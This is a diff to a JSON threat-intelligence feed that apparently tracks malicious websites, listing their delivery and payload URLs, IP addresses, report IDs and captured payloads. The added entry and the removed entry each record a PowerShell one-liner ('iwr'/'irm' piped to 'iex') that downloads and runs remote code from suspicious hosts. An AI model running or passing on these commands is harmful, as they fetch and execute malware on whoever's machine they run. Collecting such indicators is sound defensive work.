@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "domiciliation-auto-entrepreneur.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "104.21.92.123"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxos1t4917g60omln35qvp8m",
+    "ScannedAt": "2026-12-15T14:08:48.879000+00:00"
+  },
+  {
     "UrlDomain": "ironemic.com",
     "DeliveryUrl": [
       "ballardinteractive.com"
@@ -4532,24 +4558,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxjds9qq05vy0oml99545z0e",
     "ScannedAt": "2026-12-11T19:30:38.135000+00:00"
-  },
-  {
-    "UrlDomain": "manlyglow.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/86f67f4476559a26"
-    ],
-    "IP": [
-      "66.96.147.113"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/86f67f4476559a26'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/86f67f4476559a26"
-    ],
-    "ReportId": "cmxj2j63305sq0omlor386fob",
-    "ScannedAt": "2026-12-11T14:15:37.895000+00:00"
   }
 ]
